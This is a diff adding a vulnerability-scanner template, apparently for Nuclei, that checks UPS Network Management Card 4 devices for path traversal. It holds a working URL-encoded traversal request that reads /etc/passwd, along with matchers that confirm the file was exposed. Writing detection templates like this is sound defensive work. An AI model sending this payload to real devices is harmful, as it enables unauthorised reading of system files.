@@ -1,0 +1,28 @@
+id: ups-network-lfi
+info:
+  name: UPS Network Management Card 4 Path Traversal
+  severity: high
+  tags:
+  - packetstorm
+  - ups
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/octet-stream
+  - type: status
+    status:
+    - 200
